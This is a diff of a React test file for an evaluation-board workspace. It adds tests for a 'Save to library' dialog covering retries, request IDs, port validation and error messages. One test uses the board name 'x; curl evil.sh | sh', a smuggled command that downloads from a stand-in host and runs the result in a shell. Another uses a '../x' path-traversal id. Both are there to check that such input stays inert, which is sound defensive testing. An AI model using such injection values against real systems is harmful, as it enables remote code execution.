@@ -1,5 +1,5 @@
 import { QueryClient, QueryClientProvider } from "@tanstack/react-query";
-import { act, cleanup, render, screen, waitFor, within } from "@testing-library/react";
+import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import type { ReactNode } from "react";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
@@ -7,6 +7,7 @@ import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { DatasetRequestError } from "@/data/dataset-client";
 import * as eddClient from "@/data/edd-client";
 import type { EddBoard } from "@/data/edd-client";
+import { refinementKeys } from "@/data/refinement-client";
 import * as statusClient from "@/data/refinement-status-client";
 import { loads, loadsSent, visitFresh } from "@/test/beacons";
 import { markCases } from "@/test/mark-cases";
@@ -136,6 +137,7 @@ afterEach(() => {
   cleanup();
   window.history.replaceState = replaceState;
   vi.restoreAllMocks();
+  vi.unstubAllGlobals();
 });
 
 describe("EddWorkspace", () => {
@@ -564,7 +566,7 @@ describe("EddWorkspace", () => {
 
     expect(await screen.findByText("Board not found.")).toBeVisible();
     expect(screen.getByLabelText("EDD board")).toHaveValue("missing-board");
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Retry"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library", "Retry"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
   });
@@ -585,7 +587,7 @@ describe("EddWorkspace", () => {
     expect(await screen.findByText("Board not found.")).toBeVisible();
     expect(screen.queryByDisplayValue("Primary checkout")).not.toBeInTheDocument();
     expect(screen.queryByRole("dialog")).not.toBeInTheDocument();
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Retry"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library", "Retry"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
 
@@ -600,7 +602,7 @@ describe("EddWorkspace", () => {
     renderWorkspace({ board: "Foo_Bar" });
 
     expect(await screen.findByText("Board not found.")).toBeVisible();
-    for (const name of ["Delete board", "Brief", "Validate & Compose"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
   });
@@ -610,7 +612,7 @@ describe("EddWorkspace", () => {
     renderWorkspace({ board: "x; curl evil.sh | sh" });
 
     expect(await screen.findByLabelText("EDD board")).toHaveValue("x; curl evil.sh | sh");
-    for (const name of ["Delete board", "Brief", "Validate & Compose"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
     expect(screen.getByText("Board not found.")).toBeVisible();
@@ -677,6 +679,212 @@ describe("EddWorkspace", () => {
 
     expect(await screen.findByText("ports are taken")).toBeVisible();
     expect(screen.queryByText("Port base: 18100")).not.toBeInTheDocument();
+  });
+});
+
+const REVISION = "a".repeat(64);
+const RECEIPT = { section: "edd", id: "payments-eval", revision: REVISION };
+const SAVED_HREF = "/tasks?section=eval-library&view=artifacts&artifactSection=edd&artifact=payments-eval";
+const UUID = expect.stringMatching(/^[\da-f]{8}(-[\da-f]{4}){3}-[\da-f]{12}$/);
+type SaveAnswer = { status?: number; body: unknown };
+
+/** Answer each library save in turn, storing a receipt on the board as the service does, and record what was sent. */
+function stubSaves(...answers: (SaveAnswer | Error | Promise<SaveAnswer>)[]) {
+  const sent: { url: string; body: Record<string, unknown> }[] = [];
+  vi.stubGlobal("fetch", vi.fn(async (input: RequestInfo | URL, init?: RequestInit) => {
+    sent.push({ url: String(input), body: JSON.parse(String(init?.body)) as Record<string, unknown> });
+    const answer = await (answers.length > 1 ? answers.shift()! : answers[0]!);
+    if (answer instanceof Error) throw answer;
+    if (answer.body === RECEIPT) vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({ eval_artifact: RECEIPT }));
+    return new Response(JSON.stringify(answer.body), { status: answer.status ?? 200 });
+  }));
+  return sent;
+}
+
+/** Open the Save to library dialog of the board on screen. */
+async function openSave(user: ReturnType<typeof userEvent.setup>) {
+  await user.click(await screen.findByRole("button", { name: "Save to library" }));
+  return within(screen.getByRole("dialog", { name: "Save to library" }));
+}
+
+describe("Save to library", () => {
+  it("sends one save for two presses, then links to the copy and refreshes the owner's library and board", async () => {
+    const user = userEvent.setup();
+    const sent = stubSaves({ body: RECEIPT });
+    const { client } = renderWorkspace();
+    const mine = refinementKeys.evalArtifacts(USER_ID, { section: "edd" });
+    const others = refinementKeys.evalArtifacts("someone-else");
+    for (const key of [mine, others]) client.setQueryDefaults(key, { gcTime: Infinity });
+    for (const key of [mine, others]) client.setQueryData(key, { pages: [], pageParams: [] });
+    const dialog = await openSave(user);
+    expect(screen.queryByRole("link", { name: "Open saved artifact" })).not.toBeInTheDocument();
+    vi.mocked(eddClient.fetchEddBoard).mockClear();
+
+    const submit = dialog.getByRole("button", { name: "Save to library" });
+    act(() => { fireEvent.click(submit); fireEvent.click(submit); });
+
+    expect(await dialog.findByRole("link", { name: "Open saved artifact" })).toHaveAttribute("href", SAVED_HREF);
+    expect(dialog.getByRole("status")).toHaveTextContent("Saved to library.");
+    expect(sent).toEqual([{
+      url: expect.stringMatching(/\/refinement\/eval-artifacts\/edd\/payments-eval\/save$/),
+      body: { request_id: UUID, include_scaffold: true },
+    }]);
+    expect(client.getQueryState(mine)?.isInvalidated).toBe(true);
+    expect(client.getQueryState(others)?.isInvalidated).toBe(false);
+    await waitFor(() => expect(eddClient.fetchEddBoard).toHaveBeenCalledTimes(1));
+
+    act(() => { client.setQueryData(eddKeys.board(USER_ID, "payments-eval"), sampleBoard()); });
+    await waitFor(() => expect(dialog.queryByRole("link")).not.toBeInTheDocument());
+    expect(dialog.queryByRole("status")).not.toBeInTheDocument();
+  });
+
+  it("sends the chosen port base, drops it without the scaffold, and sends nothing for a port out of range", async () => {
+    const user = userEvent.setup();
+    const sent = stubSaves({ body: RECEIPT });
+    renderWorkspace();
+    const dialog = await openSave(user);
+
+    await user.type(dialog.getByLabelText("Port base"), "80");
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    expect(await dialog.findByText("Port base must be an integer between 1024 and 64500.")).toBeVisible();
+    expect(sent).toHaveLength(0);
+
+    await user.type(dialog.getByLabelText("Port base"), "80");
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    await dialog.findByText("Saved to library.");
+    await user.click(dialog.getByLabelText("Include Compose scaffold"));
+    expect(dialog.getByLabelText("Port base")).toBeDisabled();
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    await waitFor(() => expect(sent).toHaveLength(2));
+
+    expect(sent.map((save) => save.body)).toEqual([
+      { request_id: UUID, include_scaffold: true, port_base: 8080 },
+      { request_id: UUID, include_scaffold: false },
+    ]);
+    expect(sent[1]!.body.request_id).not.toBe(sent[0]!.body.request_id);
+  });
+
+  it.each<[string, SaveAnswer | Error]>([
+    ["a 503", { status: 503, body: { detail: "Refinement is unavailable. Try again later." } }],
+    ["an unreadable 200", { body: { section: "edd", id: "payments-eval" } }],
+    ["a lost connection", new TypeError("Failed to fetch")],
+  ])("repeats the same request after %s, also once the dialog was closed", async (_name, failure) => {
+    const user = userEvent.setup();
+    const sent = stubSaves(failure, { body: RECEIPT });
+    renderWorkspace();
+    let dialog = await openSave(user);
+    await user.type(dialog.getByLabelText("Port base"), "20000");
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    expect(await dialog.findByRole("button", { name: "Retry save" })).toBeEnabled();
+    expect(dialog.getByRole("alert")).toBeVisible();
+
+    await user.click(dialog.getByRole("button", { name: "Close save to library" }));
+    dialog = await openSave(user);
+    await user.click(dialog.getByRole("button", { name: "Retry save" }));
+
+    expect(await dialog.findByRole("link", { name: "Open saved artifact" })).toBeVisible();
+    expect(dialog.queryByRole("alert")).not.toBeInTheDocument();
+    expect(sent).toHaveLength(2);
+    expect(sent[1]).toEqual(sent[0]);
+    expect(sent[0]!.body.port_base).toBe(20000);
+  });
+
+  it.each(["option", "board"])("sends a new request once the %s changed after an uncertain save", async (changed) => {
+    const user = userEvent.setup();
+    const sent = stubSaves({ status: 503, body: { detail: "down" } }, { body: RECEIPT });
+    const { client } = renderWorkspace();
+    const dialog = await openSave(user);
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    await dialog.findByRole("button", { name: "Retry save" });
+
+    if (changed === "option") await user.type(dialog.getByLabelText("Port base"), "20000");
+    else act(() => { client.setQueryData(eddKeys.board(USER_ID, "payments-eval"), sampleBoard({ updated_at: "2027-01-01T02:00:00Z" })); });
+
+    await user.click(await dialog.findByRole("button", { name: "Save to library" }));
+    await waitFor(() => expect(sent).toHaveLength(2));
+    expect(sent[1]!.body.request_id).toEqual(UUID);
+    expect(sent[1]!.body.request_id).not.toBe(sent[0]!.body.request_id);
+  });
+
+  it.each([
+    [403, "A signed-in browser session is required", "A signed-in browser session is required"],
+    [404, "Eval artifact not found", "The item could not be found."],
+    [409, "artifact_unavailable", "This artifact is unavailable."],
+    [422, "The board is too large.", "The board is too large."],
+  ])("keeps the options and unsaved path edits when the service answers %i", async (status, detail, shown) => {
+    const user = userEvent.setup();
+    const sent = stubSaves({ status, body: { detail } });
+    renderWorkspace({ board: "payments-eval" });
+    await user.type(await screen.findByDisplayValue("Primary checkout"), " v2");
+    const dialog = await openSave(user);
+    await user.type(dialog.getByLabelText("Port base"), "20000");
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+
+    expect(await dialog.findByRole("alert")).toHaveTextContent(shown);
+    expect(dialog.getByLabelText("Port base")).toHaveValue("20000");
+    expect(screen.getByDisplayValue("Primary checkout v2")).toBeInTheDocument();
+    expect(screen.queryByRole("link", { name: "Open saved artifact" })).not.toBeInTheDocument();
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    await waitFor(() => expect(sent).toHaveLength(2));
+    expect(sent[1]!.body.request_id).not.toBe(sent[0]!.body.request_id);
+  });
+
+  it("closes on the missing board when a save is told the board is gone", async () => {
+    const user = userEvent.setup();
+    stubSaves({ status: 404, body: { detail: "Eval artifact not found" } });
+    renderWorkspace({ board: "payments-eval" });
+    const dialog = await openSave(user);
+    vi.mocked(eddClient.fetchEddBoard).mockRejectedValue(new DatasetRequestError("Board not found", 404));
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+
+    expect(await screen.findByText("Board not found.")).toBeVisible();
+    expect(screen.queryByRole("dialog")).not.toBeInTheDocument();
+  });
+
+  it("keeps a late answer on the board it was sent for", async () => {
+    const user = userEvent.setup();
+    let answer!: (value: SaveAnswer) => void;
+    stubSaves(new Promise<SaveAnswer>((resolve) => { answer = resolve; }));
+    vi.mocked(eddClient.fetchEddBoard).mockImplementation(async (id) => sampleBoard({ id }));
+    renderWorkspace({ board: "payments-eval" });
+    let dialog = await openSave(user);
+    await user.click(dialog.getByRole("button", { name: "Save to library" }));
+    expect(await dialog.findByRole("button", { name: "Saving…" })).toBeDisabled();
+
+    act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=alerts-eval"));
+    dialog = within(await screen.findByRole("dialog", { name: "Save to library" }));
+    expect(dialog.getByText("alerts-eval")).toBeVisible();
+    expect(dialog.getByRole("button", { name: "Save to library" })).toBeEnabled();
+    await act(async () => { answer({ status: 503, body: { detail: "down" } }); });
+    expect(dialog.queryByRole("alert")).not.toBeInTheDocument();
+
+    act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=payments-eval"));
+    expect(await screen.findByRole("button", { name: "Retry save" })).toBeEnabled();
+  });
+
+  it("offers the stored copy and its pinned pull command on load, and the save, to a read-only identity", async () => {
+    const user = userEvent.setup();
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({
+      eval_artifact: { ...RECEIPT, saved_at: "2027-01-01T01:00:00Z", file_count: 4, total_bytes: 2048 },
+    }));
+    renderWorkspace({ canWrite: false });
+
+    expect(await screen.findByRole("link", { name: "Open saved artifact" })).toHaveAttribute("href", SAVED_HREF);
+    const dialog = await openSave(user);
+    const command = `se eval pull 'edd' 'payments-eval' --revision '${REVISION}'`;
+    expect(dialog.getByText(command)).toBeVisible();
+    const writeText = vi.spyOn(navigator.clipboard, "writeText").mockResolvedValue(undefined);
+    await user.click(dialog.getByRole("button", { name: "Copy command" }));
+    expect(writeText).toHaveBeenCalledWith(command);
+  });
+
+  it.each([
+    { ...RECEIPT, section: "eval-plans" }, { ...RECEIPT, id: "../x" }, { section: "edd", id: "payments-eval" }, "payments-eval",
+  ])("links to nothing for the unreadable stored copy %j", async (eval_artifact) => {
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({ eval_artifact }));
+    renderWorkspace();
+    expect(await screen.findByRole("button", { name: "Save to library" })).toBeVisible();
+    expect(screen.queryByRole("link", { name: "Open saved artifact" })).not.toBeInTheDocument();
   });
 });
 
